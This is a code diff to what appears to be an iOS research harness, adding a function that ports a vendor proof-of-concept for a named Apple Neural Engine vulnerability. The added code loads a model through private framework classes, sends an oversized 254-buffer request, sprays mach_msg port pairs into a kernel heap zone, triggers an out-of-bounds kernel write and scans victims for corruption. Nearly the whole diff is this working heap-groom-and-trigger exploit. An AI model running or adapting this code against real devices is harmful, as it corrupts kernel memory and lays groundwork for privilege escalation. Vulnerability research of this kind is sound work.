@@ -4742,6 +4742,264 @@ static void hwxload_probe(void)
     }
 }
 
+// ===== CVE-2026-43748: ANE direct-path buffer-count OOB =====
+// Verbatim port of vendor-poc ios_poc ViewController.m:
+//   model/ (model.mil+options.plist+weights1.bin, 254-in/1-out)
+//   -> compileModel+doLoadModel -> _ANERequest(254 IOSurfaces+1)
+//   -> doEvaluateDirectWithModel -> kalloc.3072 OOB write
+// Detection: mach_msg pair spray in same zone, scan victims for diffs.
+#define CVE_IN_COUNT   254
+#define CVE_OUT_COUNT  1
+#define CVE_DRAIN      2048
+#define CVE_PAIRS      2048
+#define CVE_PAYLOAD    0xb80
+#define CVE_IN_SURF    602112
+#define CVE_OUT_SURF   0x4000
+#define CVE_MODEL_KEY  "XVRC27/mach_msg_min/model.anehash"
+
+typedef struct { mach_port_t hole, victim; } cve_pair_t;
+typedef struct { mach_msg_header_t hdr; uint8_t bytes[]; } cve_msg_t;
+
+static IOSurfaceRef cve_make_surface(size_t size, uint8_t fill)
+{
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(size / 4),
+        (id)kIOSurfaceHeight: @1,
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfaceBytesPerRow: @(size),
+        (id)kIOSurfaceAllocSize: @(size)
+    };
+    IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!s) return NULL;
+    IOSurfaceLock(s, 0, NULL);
+    memset(IOSurfaceGetBaseAddress(s), fill, IOSurfaceGetAllocSize(s));
+    IOSurfaceUnlock(s, 0, NULL);
+    return s;
+}
+
+static void cve_fill_payload(uint8_t *p, uint32_t index, uint32_t role)
+{
+    for (size_t i = 0; i < CVE_PAYLOAD; i++)
+        p[i] = (uint8_t)(0xa5u ^ (uint8_t)(index * 17u) ^
+                         (uint8_t)(role * 0x31u) ^ (uint8_t)(i * 13u));
+    uint64_t magic = role ? 0x5649435458563237ULL : 0x484f4c4558563237ULL;
+    uint64_t marker = 0x4141414141414141ULL;
+    uint64_t len = CVE_PAYLOAD;
+    memcpy(p + 0x00, &magic, 8);
+    memcpy(p + 0x08, &index, 4);
+    memcpy(p + 0x0c, &role, 4);
+    memcpy(p + 0x10, &len, 8);
+    memcpy(p + 0x18, &marker, 8);
+}
+
+static mach_port_t cve_make_port(void)
+{
+    mach_port_t port = MACH_PORT_NULL;
+    if (mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &port))
+        return MACH_PORT_NULL;
+    if (mach_port_insert_right(mach_task_self(), port, port,
+                               MACH_MSG_TYPE_MAKE_SEND))
+        return MACH_PORT_NULL;
+    return port;
+}
+
+static void cve_send_msg(mach_port_t port, uint32_t index, uint32_t role)
+{
+    size_t sz = sizeof(cve_msg_t) + CVE_PAYLOAD;
+    cve_msg_t *m = calloc(1, sz);
+    if (!m) return;
+    m->hdr.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
+    m->hdr.msgh_size = (mach_msg_size_t)sz;
+    m->hdr.msgh_remote_port = port;
+    m->hdr.msgh_id = (mach_msg_id_t)(0x58560000u | ((role & 0xffu) << 8) |
+                                     (index & 0xffu));
+    cve_fill_payload(m->bytes, index, role);
+    mach_msg(&m->hdr, MACH_SEND_MSG, (mach_msg_size_t)sz, 0,
+             MACH_PORT_NULL, MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
+    free(m);
+}
+
+static kern_return_t cve_recv_msg(mach_port_t port, uint8_t *payload)
+{
+    size_t sz = sizeof(cve_msg_t) + CVE_PAYLOAD +
+                sizeof(mach_msg_max_trailer_t) + 0x100;
+    cve_msg_t *m = calloc(1, sz);
+    if (!m) return KERN_FAILURE;
+    kern_return_t kr = mach_msg(&m->hdr, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
+                                (mach_msg_size_t)sz, port, 1000,
+                                MACH_PORT_NULL);
+    if (kr == MACH_MSG_SUCCESS && payload) {
+        if (m->hdr.msgh_size < sizeof(mach_msg_header_t) + CVE_PAYLOAD)
+            kr = MACH_RCV_TOO_LARGE;
+        else
+            memcpy(payload, m->bytes, CVE_PAYLOAD);
+    }
+    free(m);
+    return kr;
+}
+
+static void cve43748_probe(void)
+{
+    log_line("[i] cve43748: ANE direct-path OOB probe start\n");
+    @autoreleasepool {
+        void *h = dlopen("/System/Library/PrivateFrameworks/"
+                         "AppleNeuralEngine.framework/AppleNeuralEngine",
+                         RTLD_NOW | RTLD_GLOBAL);
+        log_line("cve43748: dlopen=%p err=%s\n", h, h ? "-" : dlerror());
+        Class model_cls = NSClassFromString(@"_ANEModel");
+        Class client_cls = NSClassFromString(@"_ANEClient");
+        Class surf_cls  = NSClassFromString(@"_ANEIOSurfaceObject");
+        Class req_cls   = NSClassFromString(@"_ANERequest");
+        if (!model_cls || !client_cls || !surf_cls || !req_cls) {
+            log_line("cve43748: missing ANE classes m=%p c=%p s=%p r=%p\n",
+                     model_cls, client_cls, surf_cls, req_cls);
+            return;
+        }
+        // find bundled model/ dir
+        NSString *mdir = [[NSBundle mainBundle]
+            pathForResource:@"model" ofType:nil];
+        if (!mdir)
+            mdir = [[[NSBundle mainBundle] resourcePath]
+                    stringByAppendingPathComponent:@"model"];
+        NSFileManager *fm = [NSFileManager defaultManager];
+        BOOL isdir = NO;
+        if (![fm fileExistsAtPath:mdir isDirectory:&isdir] || !isdir ||
+            ![fm fileExistsAtPath:[mdir stringByAppendingPathComponent:@"model.mil"]]) {
+            log_line("cve43748: model dir missing: %s\n", mdir.UTF8String);
+            return;
+        }
+        log_line("cve43748: model dir=%s\n", mdir.UTF8String);
+
+        NSURL *murl = [NSURL fileURLWithPath:mdir isDirectory:YES];
+        NSDictionary *opts = @{
+            @"kANEFModelCacheIdentifierUsingSourceURLKey": @YES,
+            @"kANEFCompilationInitiatedByE5MLKey": @YES,
+            @"kANEFCompilerOptionsFilenameKey": @"options.plist",
+            @"kANEFModelType": @"kANEFModelMIL",
+            @"kANEFNetPlistFilenameKey": @"model.mil",
+        };
+        id client = ((id (*)(id,SEL))objc_msgSend)(
+            (id)client_cls, @selector(sharedConnection));
+        id model = ((id (*)(id,SEL,id,id,id,id))objc_msgSend)(
+            (id)model_cls,
+            @selector(modelAtURLWithSourceURL:sourceURL:key:cacheURLIdentifier:),
+            murl, murl, [NSString stringWithUTF8String:CVE_MODEL_KEY], nil);
+        if (!model) { log_line("cve43748: modelAtURL nil\n"); return; }
+        log_line("cve43748: model=%p\n", model);
+
+        NSError *err = nil;
+        BOOL ok = ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
+            client, @selector(compileModel:options:qos:error:),
+            model, opts, 2, &err);
+        log_line("cve43748: compile ok=%d err=%s\n", ok, nserr_str(err));
+        if (err) { log_line("cve43748: compile err=%s\n",
+                            [[err description] UTF8String]); return; }
+        err = nil;
+        ok = ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
+            client, @selector(doLoadModel:options:qos:error:),
+            model, opts, 2, &err);
+        unsigned long long ph = ((unsigned long long (*)(id,SEL))objc_msgSend)(
+            model, @selector(programHandle));
+        log_line("cve43748: load ok=%d ph=%#llx err=%s\n",
+                 ok, ph, nserr_str(err));
+        if (!ph) { log_line("cve43748: no programHandle, abort\n"); return; }
+        log_line("[!!!] cve43748: PROGRAM HANDLE = %#llx\n", ph);
+
+        // build request: 254 IOSurface inputs + 1 output
+        Class scls = surf_cls;
+        NSMutableArray *inputs = [NSMutableArray arrayWithCapacity:CVE_IN_COUNT];
+        NSMutableArray *iidx = [NSMutableArray arrayWithCapacity:CVE_IN_COUNT];
+        NSMutableArray *outputs = [NSMutableArray arrayWithCapacity:CVE_OUT_COUNT];
+        NSMutableArray *oidx = [NSMutableArray arrayWithCapacity:CVE_OUT_COUNT];
+        int made = 0;
+        for (uint32_t i = 0; i < CVE_IN_COUNT; i++) {
+            IOSurfaceRef s = cve_make_surface(CVE_IN_SURF,
+                                              (uint8_t)(0x41 + (i & 0xf)));
+            if (!s) { log_line("cve43748: IOSurfaceCreate in %u fail\n", i); break; }
+            id so = ((id (*)(id,SEL,id))objc_msgSend)(
+                (id)scls, @selector(objectWithIOSurface:), s);
+            CFRelease(s);
+            if (!so) break;
+            [inputs addObject:so];
+            [iidx addObject:@(i)];
+            made++;
+        }
+        for (uint32_t i = 0; i < CVE_OUT_COUNT; i++) {
+            IOSurfaceRef s = cve_make_surface(CVE_OUT_SURF, 0x61);
+            if (!s) break;
+            id so = ((id (*)(id,SEL,id))objc_msgSend)(
+                (id)scls, @selector(objectWithIOSurface:), s);
+            CFRelease(s);
+            if (!so) break;
+            [outputs addObject:so];
+            [oidx addObject:@0];
+        }
+        log_line("cve43748: surfaces made in=%d out=%lu\n",
+                 made, (unsigned long)outputs.count);
+        if (made < CVE_IN_COUNT || !outputs.count) {
+            log_line("cve43748: not enough surfaces, abort\n"); return;
+        }
+        id req = ((id (*)(id,SEL,id,id,id,id,id))objc_msgSend)(
+            (id)req_cls,
+            @selector(requestWithInputs:inputIndices:outputs:outputIndices:procedureIndex:),
+            inputs, iidx, outputs, oidx, @0);
+        if (!req) { log_line("cve43748: request nil\n"); return; }
+        BOOL val = 0;
+        if ([req respondsToSelector:@selector(validate)])
+            val = ((BOOL (*)(id,SEL))objc_msgSend)(req, @selector(validate));
+        log_line("cve43748: request=%p validate=%d\n", req, val);
+
+        // spray mach-msg pairs into kalloc.3072 zone
+        mach_port_t *drain = calloc(CVE_DRAIN, sizeof(*drain));
+        cve_pair_t *pairs = calloc(CVE_PAIRS, sizeof(*pairs));
+        for (uint32_t i = 0; i < CVE_DRAIN; i++) {
+            drain[i] = cve_make_port();
+            cve_send_msg(drain[i], i, 2);
+        }
+        for (uint32_t i = 0; i < CVE_PAIRS; i++) {
+            pairs[i].hole = cve_make_port();
+            pairs[i].victim = cve_make_port();
+            cve_send_msg(pairs[i].hole, i, 0);
+            cve_send_msg(pairs[i].victim, i, 1);
+        }
+        for (uint32_t i = 0; i < CVE_PAIRS; i++)
+            cve_recv_msg(pairs[i].hole, NULL);
+        log_line("cve43748: spray done, triggering\n");
+
+        // trigger
+        err = nil;
+        ok = ((BOOL (*)(id,SEL,id,id,id,unsigned,NSError**))objc_msgSend)(
+            client, @selector(doEvaluateDirectWithModel:options:request:qos:error:),
+            model, @{}, req, 2, &err);
+        log_line("cve43748: trigger ok=%d err=%s\n", ok, nserr_str(err));
+
+        // scan victims for OOB corruption
+        uint8_t *exp = malloc(CVE_PAYLOAD), *act = malloc(CVE_PAYLOAD);
+        int hits = 0;
+        for (uint32_t i = 0; i < CVE_PAIRS; i++) {
+            kern_return_t kr = cve_recv_msg(pairs[i].victim, act);
+            if (kr != MACH_MSG_SUCCESS) continue;
+            cve_fill_payload(exp, i, 1);
+            size_t first = SIZE_MAX, changed = 0;
+            for (size_t j = 0; j < CVE_PAYLOAD; j++) {
+                if (act[j] != exp[j]) {
+                    if (first == SIZE_MAX) first = j;
+                    changed++;
+                }
+            }
+            if (first != SIZE_MAX) {
+                log_line("cve43748: HIT victim=%u first_diff=%#zx changed=%zu\n",
+                         i, first, changed);
+                hits++;
+                if (hits > 8) break;
+            }
+        }
+        log_line("cve43748: scan done hits=%d\n", hits);
+        free(exp); free(act); free(drain); free(pairs);
+    }
+    log_line("[i] cve43748: done\n");
+}
+
 // ===== E5RT probe: load system .hwx via Espresso C API =====
 // e5rt_program_library_create -> retain_program_function ->
 // program_function_load_for_execution => ANE programHandle (H11 direct path)
@@ -10792,6 +11050,7 @@ static void vmprot_probe(void)
         SWEEP_PHASE(svc_open_census);   // enumerate reachable services (no requests)
         SWEEP_PHASE(ane_recon_probe);   // ANE/AVD user-client type census (open/close only)
         SWEEP_PHASE(ane_safe_probe);    // VALID ANE SendRequest only - in-bounds, no OOB
+        SWEEP_PHASE(cve43748_probe);    // CVE-2026-43748: 254-buffer request -> kalloc.3072 OOB
         SWEEP_PHASE(anehwx_probe);      // system .hwx direct load -> programHandle (no MIL)
         SWEEP_PHASE(hwxload_probe);     // weightBufs-recipe patched-hwx load -> programHandle
         SWEEP_PHASE(e5rt_probe);        // Espresso e5rt API -> ANE program load
